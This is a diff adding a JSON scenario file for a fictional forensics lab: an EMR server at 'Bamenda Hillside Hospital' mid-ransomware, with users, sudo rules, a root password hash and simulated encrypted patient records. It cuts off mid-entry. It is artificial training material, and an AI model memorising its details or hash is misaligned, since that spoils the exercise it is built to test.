@@ -1,0 +1,806 @@
+{
+ "id": "bhh-emr01",
+ "version": 1,
+ "title": "Bamenda Hillside Hospital: EMR server during ransomware",
+ "description": "Fictional Linux EMR server bhh-emr01 (10.50.0.20) at 02:05 UTC on Saturday 21 Nov 2026, while ransomware is still running. Collect evidence in the right order; do not destroy it.",
+ "hostname": "bhh-emr01",
+ "user": "wsresponder",
+ "cwd": "/home/wsresponder",
+ "now": "2026-11-21T02:05:00Z",
+ "motd": "bhh-emr01 (Ubuntu 22.04 LTS). FICTIONAL LAB MACHINE - no real patient data.\nIncident WS-SOC-2026-0611 is open: read ~/notes.txt first.",
+ "env": {
+  "TZ": "UTC"
+ },
+ "users": [
+  {
+   "name": "root",
+   "uid": 0,
+   "gid": 0,
+   "group": "root",
+   "groups": [],
+   "home": "/root",
+   "shell": "/bin/bash",
+   "gecos": "root",
+   "password_sha256": "dc3e6ddb4ed06f77a9cb191a90cd47e20809415eed6ad0ccdbacf93948e5a5a7",
+   "password_salt": "emr-lab-root-"
+  },
+  {
+   "name": "d.che",
+   "uid": 1001,
+   "gid": 1001,
+   "group": "d.che",
+   "groups": [
+    "sudo"
+   ],
+   "home": "/home/d.che",
+   "shell": "/bin/bash",
+   "gecos": "Che Divine (IT officer)"
+  },
+  {
+   "name": "emradmin",
+   "uid": 1002,
+   "gid": 1002,
+   "group": "emradmin",
+   "groups": [
+    "sudo"
+   ],
+   "home": "/home/emradmin",
+   "shell": "/bin/bash",
+   "gecos": "EMR vendor admin"
+  },
+  {
+   "name": "emr",
+   "uid": 998,
+   "gid": 998,
+   "group": "emr",
+   "groups": [],
+   "home": "/srv/emr",
+   "shell": "/usr/sbin/nologin",
+   "gecos": "EMR service"
+  },
+  {
+   "name": "postgres",
+   "uid": 117,
+   "gid": 123,
+   "group": "postgres",
+   "groups": [],
+   "home": "/var/lib/postgresql",
+   "shell": "/bin/bash",
+   "gecos": "PostgreSQL administrator"
+  },
+  {
+   "name": "syslog",
+   "uid": 104,
+   "gid": 110,
+   "group": "syslog",
+   "groups": [
+    "adm"
+   ],
+   "home": "/home/syslog",
+   "shell": "/usr/sbin/nologin",
+   "gecos": ""
+  },
+  {
+   "name": "wsresponder",
+   "uid": 1050,
+   "gid": 1050,
+   "group": "wsresponder",
+   "groups": [
+    "adm"
+   ],
+   "home": "/home/wsresponder",
+   "shell": "/bin/bash",
+   "gecos": "Wouri Shield responder"
+  }
+ ],
+ "groups": [
+  {
+   "name": "adm",
+   "gid": 4,
+   "members": [
+    "syslog",
+    "wsresponder"
+   ]
+  },
+  {
+   "name": "sudo",
+   "gid": 27,
+   "members": [
+    "d.che",
+    "emradmin"
+   ]
+  },
+  {
+   "name": "emr",
+   "gid": 998,
+   "members": [
+    "emr"
+   ]
+  }
+ ],
+ "sudoers": {
+  "wsresponder": [
+   "/usr/bin/ss *",
+   "/usr/bin/ls *",
+   "/usr/bin/cat /home/emradmin/*",
+   "/usr/bin/cat /srv/emr/*",
+   "/usr/bin/sha256sum *",
+   "/usr/bin/find *",
+   "/usr/bin/stat *",
+   "/usr/bin/file *",
+   "/usr/bin/strings *",
+   "/usr/bin/lsof *"
+  ]
+ },
+ "dirs": {
+  "/srv/emr": {
+   "mode": "0750",
+   "owner": "emr",
+   "group": "emr",
+   "mtime": "2026-11-21T01:09:50Z"
+  },
+  "/srv/emr/records": {
+   "mode": "0770",
+   "owner": "emr",
+   "group": "emr",
+   "mtime": "2026-11-21T01:09:50Z"
+  },
+  "/srv/emr/db": {
+   "mode": "0700",
+   "owner": "postgres",
+   "group": "postgres"
+  },
+  "/tmp/.x11-unix": {
+   "mode": "0755",
+   "owner": "emradmin",
+   "group": "emradmin",
+   "mtime": "2026-11-21T00:58:02Z"
+  },
+  "/home/wsresponder/evidence": {
+   "mode": "0700",
+   "owner": "wsresponder",
+   "group": "wsresponder",
+   "mtime": "2026-11-21T02:05:00Z"
+  },
+  "/home/emradmin": {
+   "mode": "0750",
+   "owner": "emradmin",
+   "group": "emradmin"
+  }
+ },
+ "files": {
+  "/srv/emr/records/maternity_P74264.json.lock": {
+   "content": "ARmryHF6Ko3BF41vNj4c13TnjnqmdTJKkWPomO3QCZfcvNEsc3zhzZGhohwy6bSz73gExUtQUDl4kKbSMuV2Aj9koLvZLY5im5ij2oGKqPzuDJU2CtiS8HQYwSP4cBAW/F8HXDwHwYukKdfdJEFfDumizYy7eabYuR+i+aLUDW4tlWqlDf1N4Qau2pT5vE6akxrGmNDAzUMm0P6oPhYnp42zEEE=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:08:02Z"
+  },
+  "/srv/emr/records/maternity_P95004.json.lock": {
+   "content": "flw0d+vbdtOMHeGa4X4fQ3ntSqwEnI+ubBIWGB41ke17ILrFmTKVqN+kJOT7PF+yHZRUHwzRt92VY4SDDuZTxOmV5jXyE60A6CXH60fnU5F926DaoCV2WE7pHZ2lDuEZ71QMwuh/vacN7z2T9GjYM5gpCeyJQKoIXfAWyOQ5awFl2RId4KZK6g9P8QfRWvwDfvRDhBdszfVvm1K7pTf++S0tWTWqX8oy/ynI462O\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:08:19Z"
+  },
+  "/srv/emr/records/maternity_P48004.json.lock": {
+   "content": "/2Vn9aRAEt/36QJuB/WjYtoZc5RMPogWCsTZF3El66UqXbk1dE0ddYEasu00lmDsrT2U6DQgVKTI6kMIqvMx3Pv8cfVrBICUdbNZs3DPIMI9vqrvk12FW9t4S4uXxbPFXgDm2HI55rRrS2nWe5ZqAfQk\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:08:34Z"
+  },
+  "/srv/emr/records/maternity_P74691.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"maternity\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/maternity_P88187.json.lock": {
+   "content": "mvVwMXIEx75sNO86HoJdzNkNE1jRlSTeX94C96LYPxdEJAznLdUvlmdGIJf+ppUxoLXZOhtJFFOk4HLPDITVWAFZld469VibMjmdruVUfOG/RRACW0/0+RbKXDJtzvhwrsBHz+MtW8886/Ek99l2+OvXOY3PiJLKlEHTcJpEaKxCVx/ltg==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:08:43Z"
+  },
+  "/srv/emr/records/maternity_P31283.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"maternity\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/maternity_P97857.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"maternity\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/maternity_P61787.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"maternity\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/maternity_P23793.json.lock": {
+   "content": "9MpVaaSyko8r3zG1rDhTUw496USNcI7h14zBw23M8TN5Wg7mRm3tNFcaiLTDDA/FM5uU8pZPTgLobkfdcMJM8jyEt2MEqxiRQF1y1Wl1Yi3Qp8hpq8XYToEjf5eRqSRn/7En+fKdmzCSpJQRFS9wNVIb92+iIu9RHc+nH5SGtPsr78iopK+D8DrrJFrXRo3I/b0=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:08:56Z"
+  },
+  "/srv/emr/records/paediatrics_P23864.json.lock": {
+   "content": "HarIUV7+Lm9AqL+6YAV6AZ0azbaNbfAj/EGcFbP5iLjbFEbzeVGZR6ROANsS6e552LInJcHYmqMRpVznapE6NLkbiwFEHT0BEgY+Aa9QJ2KfH2BS1xzUlhcz\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:12Z"
+  },
+  "/srv/emr/records/paediatrics_P38498.json.lock": {
+   "content": "elWycjtx3sU1oBxYSczdNQB8tL+ywV8OqNaHeu+ZCpPMEwqulOvWbWwMmzKm8XdThrUIEAGh4Henf1Of32HPOkYhAVC6UlCDp5x0Gtl1Vj/00itDFeKsd9LvjbO1srVgHVWzVkKwbQyHl+HoBfJAfFAfU39iq4FTNiHi49RYamWOOyN7GI+J7OaVYNt2KoKoCgb+kMxHKFQ=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:19Z"
+  },
+  "/srv/emr/records/paediatrics_P34014.json.lock": {
+   "content": "5eGV3M0iXyB0mo+xAJsNKsLHxPtXipeVsFy7l3NFRh/4cferXF6QbXqNZ5negeTQFOsz5uGtWVAmyV0oouD3birZpM23LoObJijExGAkkVGybMvgtvBsrE3MIKbeesP1cDSx7vPpv/5A7ZKwDELIW8n5odybnCWAz3Xq3vS7aJZddArGVBwGi4fHkLK4ORk7G64JpXYiiVMTHA==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:24Z"
+  },
+  "/srv/emr/records/paediatrics_P93892.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"paediatrics\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/paediatrics_P71740.json.lock": {
+   "content": "qwIBW+aXJSfeLtwEbXBcRs1mps4densYXs4v87/D/hOqwVaAlB5ilDbobIqOXWR2ITRJsonxQQk+CEuA3E5n+CXVjfJeHhR7qDZ/882i1FPCos3MhWnrd8BuSXWasjVOseLAiBR9C+ZECUmk8eMxO1Zn0Lk42DoFjFLPJPeHRZM/2ZAd9cd5QWoE3/G1O6L3DJhVwVLkuOTFJDs=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:42Z"
+  },
+  "/srv/emr/records/paediatrics_P53545.json.lock": {
+   "content": "GPu1fFPkoYXqJxAtImNLsM0jKDZKvx0CrZNsCEpYZb9Bw9HwnB+x5AsXFB/PbV3IvbRWoqq3Kx2SMVe5HfGq91bQnHFmbUJbnSPkQFCEH3U+SvlneAUaMq7fDWFtL31h0aDZHkJnygog0EneFOD5erRCY2k=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:48Z"
+  },
+  "/srv/emr/records/paediatrics_P27492.json.lock": {
+   "content": "NwQscBKd0GyFCczBJOPKYC4EnglEltSQi9gcttkq/3VPHfPr/idsQJpF4FkJVinrJqEp628Wy4v+tEylR84FBKgQP8JPzbq7X89fdHmM5yvc5okSQ6DeFNczsM9wRaAMhf2Aas4RyDoETOXVqGRWIdvQ5jA6ZS4/u1TaVyE=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:51Z"
+  },
+  "/srv/emr/records/paediatrics_P32897.json.lock": {
+   "content": "5UInGVJjD8t9zFq6vRBurymypN6chJ8V8gszafq0ufUG+WKOBxEM5Mgr5pu9WqkxWYccMBxMmmxQFTmHHd7BGw8O4E1D+bVQ2Egb9Vzx02grugq/kIwHEcJomowBfdx0SNvFc+tH/pD+NPQZY84q3COIZSnQJ2Ju5fSilijkeqXJyBIzbhtIYkbKuQFo4On+k0mPcQJFRA==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:09:57Z"
+  },
+  "/srv/emr/records/paediatrics_P52402.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"paediatrics\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/paediatrics_P39076.json.lock": {
+   "content": "BqrrQl0HuoS5hYuAtnVR2DyC0pRQky2qNvCI0obUQ+jR1izWKb4YN28w8yoD4drWJCXYHMiw+xU5On2vc1lGuhTGHXi6nTtUt9j0h8f3XYXqOiTTG5r7DmhO0ytS\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:10:03Z"
+  },
+  "/srv/emr/records/surgery_P47819.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"surgery\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/surgery_P30958.json.lock": {
+   "content": "vYTMM85KBBen5tZHbOyZJ1IXtXMmXdZ5D2VPFL4zYaDdsS7MNoAd2D4fjO2aHjYt/hjsQFfKjRAs/A3cxDYpiBznmHR4sw7cMOQ4Jh2gYLVu64nAYycrTtCHxnEUVY3lSoKWI4yO2C1ZhdUW4ojho1rPWkuMeHhBbVJV+FF1doGeDYnSi1t5pJFdiGoUmF+rDA==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:10:17Z"
+  },
+  "/srv/emr/records/surgery_P23197.json.lock": {
+   "content": "pTFL9d2dU7NyInBLT3ymVSCx/oHbkqhTfo3MIHnR5WMWI3iMSyqa5qMlISX5JTIZeZtKvLf3tVgDD6b3Mr8GOLGw3D//LVMnjFvmZVZ5IQ5fyDAr+fk+Sw1TQLt1RPoRRB6s5mlgYl/C0+tg\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:10:36Z"
+  },
+  "/srv/emr/records/surgery_P49933.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"surgery\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/surgery_P42000.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"surgery\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/surgery_P58604.json.lock": {
+   "content": "+R6KVktnBv1NQ+I2SA3nF6GnZqUCvfYEd7DTNA/fqvZhJNdhBdYXd/9pSV11tKpacb22MGxm9IkgdL8yEcbpPdCcX7ZN6f8Ipr/qwrhLY4BTG1l6nRdURKxSnpWHVXM1l2JF2hzUJ0yB0YcH8Mx3v39U2Sua4E9TLEHpM0zgtT38X5DAn7X0Fg5daPqjV/bp3lFxnt/P9QfX7uRIda02XHHftsrh55A//g==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:10:50Z"
+  },
+  "/srv/emr/records/surgery_P68723.json.lock": {
+   "content": "t6UyaK7bBTA6hZnj4oas3W6QphW8mFc70i+G1RLdQ8/9ZBZItal6X1+V8i27FaIFH4FRuf5TXYtMDosJgUkVazi+UCiSfBiEHVF+1k8IJ6D9QMz7MKjI2+OpKb1XqJtouX5MLd7YWqlnYGVuzOqxriiYkoBtjNuibjktId4b\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:10:54Z"
+  },
+  "/srv/emr/records/surgery_P57192.json.lock": {
+   "content": "s0NNOo9psKZyUb5EHYCUbtNpe0gpKh+DeDEmw2FrxzJNYk6v8zegTV0kqnyZoGgiwwgv1BlT2WJoGetjIxA5LnnA6igWOg4nQmjPbAPP2LTgVdsZINkyB4WzLHDLipNi/ngGUieEc3IHL0Hbw/lcwspmyYSmFvZhNXffelj7DAA9iQ==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:10:57Z"
+  },
+  "/srv/emr/records/medicine_P63353.json.lock": {
+   "content": "IfP7aTcQ60r2h7DUYQepi1I6lp9JWgmyJxxpsUZtymiSzQKy/939VTGid9+0y0MQ+ZnCmC4ljhK7Vu+txldXN1z7REAGvD2yZUb697jfS+ALTIQnWRTdTnHozu1XL8zME0bGKPtspO7lSpmcFQfP4n0TMB6inf3HrJ/pdBL49XdnE0CIsGtn/QviyAyxO3MQgMfvFSjTH9V1ABnCySlnHo2K4A==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:11:13Z"
+  },
+  "/srv/emr/records/medicine_P45996.json.lock": {
+   "content": "fhO+m11UFwDbbfStcD0gibvEbF7EodkS12OasPaIig/A2nv4LWHyUMxI04ReImhuaRXsPboIYSlhUFW5TqR3ECMf9pWr6Nyp/vuyNukX1FAEy/7kwwpq1Z9lfhm1\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:11:31Z"
+  },
+  "/srv/emr/records/medicine_P73452.json.lock": {
+   "content": "LpFjmQv3IVD8wc7bNS+T7mdMmy+vMVix98hIn/nP7Tvw8y0jfITKlNxoNsBpfRWkAq2fRXmXYq7O1ojfrfHWHWCf9rma1a5ihb+qg2NK3LMKDghFjT0CD2M0rleyV3OPPtqyiJrpYkCSkUqooroR8fStVezZaIqT7Eowj5LcgNBRwZq5A7xU\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:11:37Z"
+  },
+  "/srv/emr/records/medicine_P50001.json.lock": {
+   "content": "p1zgf6Bea6DP4+ni3To6TZAYNQhDVm0MAHpcQNldfCcMrCVze6FUt2ogyvmnYNQLOlAa+qc2jNQ6VS5A8wV0H+lsL/G6Y3zG9DSoKY41bHsbbCvAj0IEC7X0vRo/bg5+DODara1D7QZBIuVphtEXZII8Abz2UUm0fSAMq4/AKrzatd9eRUg=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:11:42Z"
+  },
+  "/srv/emr/records/medicine_P22767.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"medicine\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/medicine_P39141.json.lock": {
+   "content": "WMC0g/JZCnSfwqp3ldM03FHUTU+Lz8Z2nF99m/INTu9unU2nAcXTyrPc2czzf85hmpsHtn5ZcyFaYN7S9UTMAU3BVtPAJF5Dy6vmJYtU4w2zwglLdO5yREHCr5ae+vnekBwTen/Ta92ciV9s8ZitKYTDqeIiCExmIfx2MLXbho1HVNBVKeZibJNTwHieR5C1Gw==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:11:52Z"
+  },
+  "/srv/emr/records/medicine_P52183.json.lock": {
+   "content": "FQ62dHQGJuXvgj1u/KCEraJZlGwyYLBEKq7rjXC47LZW559Lx7sBBPAsIcMeKebRdo9eP3ddFKQny64Fb4386SSSFrDSbt0hJQNXkbQMHL56E2wyepOStHoS2VSVo5Sd1CtasfftpQ==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:12:07Z"
+  },
+  "/srv/emr/records/medicine_P82362.json.lock": {
+   "content": "t1CJFkFBW1cNVYqD29LG+1rSWIqZFdRg9KIajpDbSrTQSKSGydx5LK3qHVWT7Osxg1Fzu4xB3tfbIcV7ga/ajDzspisxzEU3LB6d5eASuASvvSZfQcSR9uLbfn2N6+0ajqLLyPLGBxl40p4kChlG/KPz\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:12:21Z"
+  },
+  "/srv/emr/records/medicine_P64683.json.lock": {
+   "content": "XFgMx0HVCl03y89C7kUm/9AI3T67/186Jf+nd/gJSmFN5S8hO5wa9W4j3hIVnLZX3Q0N4mbeOUeQtn6FFp4ZzEmMaJbpOPDlNndq7wsEjBemUDys39KWlzmgCMHYZKXJfWAy+9/4xwO8JtnO39KIh3RDcRi2elzdneRI\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:12:28Z"
+  },
+  "/srv/emr/records/medicine_P79606.json": {
+   "content": "{\"note\": \"FICTIONAL TRAINING RECORD - no real patient\", \"ward\": \"medicine\", \"status\": \"not yet encrypted\"}\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-19T15:22:00Z"
+  },
+  "/srv/emr/records/medicine_P47086.json.lock": {
+   "content": "G9JtTEbupctpUntWnKY6OA17H25csidF33bdxPLjoXXRg0fhyieFgsjwMUOSG+Tee94MY5MPbZH1JPV/sflAoACUaUC1lcYY7qhid+ZEj3lw+RyKWb3OhTIE8pMBC/iJ7j9/zCbj0P2lptk5lj2WCZzLCvzbZXRX+WGrNg==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:12:32Z"
+  },
+  "/srv/emr/records/medicine_P31628.json.lock": {
+   "content": "WJJltLUQ2kehFIfa+NF9M6FC+q7uJl5CA1/C2F1+o7VN8qZPSc9nqf/ZHnxTfnRhYxD0IZ4kG5NLjrWrGi/PAE5lXkzi8OrIr8uoKFjSkxwmN4QolswzANBszXpFPS25jTbDruGVWqpUdogsULDuIcUWA4P3WA268usL6aW3STIJ21v8zMLtj+Q9Knh/7knjkF/s038asij2C9UU9HERZnlnJYqHJhjM\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:12:35Z"
+  },
+  "/srv/emr/records/medicine_P90086.json.lock": {
+   "content": "J8BjrgLtb4k97h8hrpk/hOXmn6hHXjr0SAiyvuAv5YFDNbwo0AJ7GL07HHfL+xM7lZCZ96fs+od5FqiG5gHD8kPj+bRS8KEx2Vat8ieyFl45XDW8vwNhTQP3dkhw6jBJH3098La/dCTmrcF2iN6SVzAXibfXRmthrwJ5OUAZf4eVuiJOYl4t69yXXkeQ/iYNOMt1\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:12:52Z"
+  },
+  "/srv/emr/records/lab_P92072.json.lock": {
+   "content": "/ED4jijSkwiUUtwKNal4WmIFFaxJnaJJ8lTMlTEvjCtm7YVgXxkixpE6tC85ihO10NlS4Gv/PA45KYOV1TNvWLKrBUp+UrUCt4C5avi9jRGo+r49G3I6VDTXqAlYV8n8YP/BPZuEAdiFsNqajQa8xLHbhddPjZWwIOUoIWEQceOacZ/+QopBLNnsMuqJXGg9ysPJnGTM3T80Rw+kSlbuzYinYJSAWGZl8o8GIBMM5BGQ1NfG\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:13:05Z"
+  },
+  "/srv/emr/records/lab_P19084.json.lock": {
+   "content": "HWPx4iwaRYJ60PWzF7XqK9ff+TY90r+PnChC4Ne/lODBIPTHNOKbCsC4rlHGTYQNAVnuqI/vXfevMFNlZ3HFaNcuGYorF3+7lPFOX8IerhQpDsoCICOYz0MXWf11GmMcNqcZ4GpI9CNiJDGPlZ8SnRCoPIJNnM7WhwqUGxREaAOCK6k=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:13:12Z"
+  },
+  "/srv/emr/records/lab_P11153.json.lock": {
+   "content": "gPd7Untpva2+KYswQ9cXwYHTxIsgUiE+jEf2tfV4wEc/F+3b/xfgSs7wi7RV4MzZTceBNulIOdJWGFl/syfnS2w0wuijxbRImAMbtU4tqIAHyeOc3rReFv5HIsDzKdBr50nRh5mkkEWjGlWefizl+VhNLVh9yA==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:13:20Z"
+  },
+  "/srv/emr/records/lab_P38769.json.lock": {
+   "content": "bTRznUrpi/+MoaBaA4TXkvazy5tLgsOwDnIzgV0Loqkc7h5atVMZS47DUcT6R3WylRg6zxmI7oSg++XF0/NJZShfqdoXWmNVQg04mr+2f0Ch7E5Ihf3aGkFOpHGBGxu4I6ON5foIm4CTHUn4Hk2Lcbdg5TfpgL3ayvdl9tXwtM8QE1+nSVpffCTt6kT6eLNMuFa5H8OKCJTmz8wzlNCaAGrBkb/F3+MeqBB94I3Ohr+J\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:13:31Z"
+  },
+  "/srv/emr/records/lab_P94741.json.lock": {
+   "content": "UR27dtzPWe4JEnTyLWoVfXA+UHE6ZY7a1uNXaogYkI1KeaLTIRQIzKDd25MxvYvHc/hF+Z0lwmZN2wfRPVIocHZZfL3yZcnZhQ7jE1MlWHc1Y0gl2YB+p9lgdygYkYgXuo1tQOpAxxXLytFl\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:13:47Z"
+  },
+  "/srv/emr/records/lab_P55438.json.lock": {
+   "content": "9VSsRaGoeUg6rMvhQPY4ex1EJMpdu4C1a6/96FFLlCgGM5OI3krrIqslsIJRMnLwquzLAiRqPUbRMEL2rR1qXIlaO0Gue2L/1kVM/65RoWxvmlymy/pdLTB8I+2UX+zr/I+xWWjKOzI1YGQU5Z4QsNKFFNjIciC+rY09KAhX4hegYNDGTEwKYw==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:13:53Z"
+  },
+  "/srv/emr/records/lab_P89659.json.lock": {
+   "content": "OKODVdrK785azyUwcIMKNt8k8QvUEvYQvbOv5fTNnoy6g20CyZ48+mf/0OxeXI7uY4Y29mG//P4xtWzlJCiddtKQejzn8XBf+Z73KYCnmPDn7HnIqGt0hyyvDSQJLjTW9hFUL3qToZh444q8g6o8N+K1J6vRFqJ+Yw7VaWkPqlMjzprktotMeKoQOX4oos1oEqhn0mg=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:14:00Z"
+  },
+  "/srv/emr/records/lab_P52600.json.lock": {
+   "content": "/cVb3og50UBqgbFFVSs9UApxJCYett3Nhoz66ATHN8PvnwcFXMQaS8Mwq7fZHKHyaeDxV+JwTuUv40vH4oyeaZB6TXLwa33yd1PIPsMihrWNc4QVYuztwwvHYjSoXIWP/vg0+1eQ4Q==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:14:20Z"
+  },
+  "/srv/emr/records/lab_P36427.json.lock": {
+   "content": "BEc59J9MWg/ucy0Z0Sy/x1+DO2/E3VOXWSlGJZdtAEusOL6DseYlQQzczbxsZc7JED5WdhzPbXiFCBImrZYMj3HDL9i2kY80DKb7ZvkD8SrUbQVJsScJCafwxLBptb6HWMeSYQY9xvznh14YQI/nSImh3DHEFBJ5hZAVgpCVhM0O8FfcOQC2UrAvQ2S632xYbiewhRY=\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:14:39Z"
+  },
+  "/srv/emr/records/pharmacy_P95711.json.lock": {
+   "content": "dxvl0mqOhavxiLX+94DnhwF/gDQ9rQkbt8B0w3PKDCj/uPmQU6x78ITxjuNXzTGFJlFY2yys5dCDCX0+Mm2IS0GO9CMhY09uYX3r1hB14V50S98EKQgnu9WA\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:14:52Z"
+  },
+  "/srv/emr/records/pharmacy_P66936.json.lock": {
+   "content": "OX5wNvLQ/3bH+8f2APrjM4LKkrqRgrX9BzkTjKHSlRYW6f4tSWYO23uJzytWXHgjPCPoOx/dbd4c9VT7U19PCs9HFmoUPmATjRaPhQDUt5TDt8QPbtBPlOzEQ35roWlSLTenUHnarDplh6wyQiHCJ/hjJN03A2FvkGGgXQ==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:15:02Z"
+  },
+  "/srv/emr/records/pharmacy_P92580.json.lock": {
+   "content": "IewyI88m1QugrWNQTUkTkYDhb1JFJwU7gwQH6agCCvkXSdXA+9tqXhnWFX4NtefVBblEwonhZtGRFshY255+zUpoURa3BG/683ARcGnjFyCkBDTrJXWbubVuspGNHg==\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:15:15Z"
+  },
+  "/srv/emr/records/pharmacy_P49393.json.lock": {
+   "content": "isPHBHcUdbcQd1WrY/VgyUALKsObXk8Pnu8oHYtmuTWU5CKSoq8vGnuSdo5+XxFq090EVCEx9Ptf9YDt02QYiR2mRBd7K2MsQkkFwJD7AEqnCe/agOk+giOOW1vR93J4yl1l\n",
+   "owner": "emr",
+   "group": "emr",
+   "mode": "0660",
+   "mtime": "2026-11-21T01:15:29Z"
+  },
+  "/srv/emr/records/pharmacy_P12047.json.lock": {
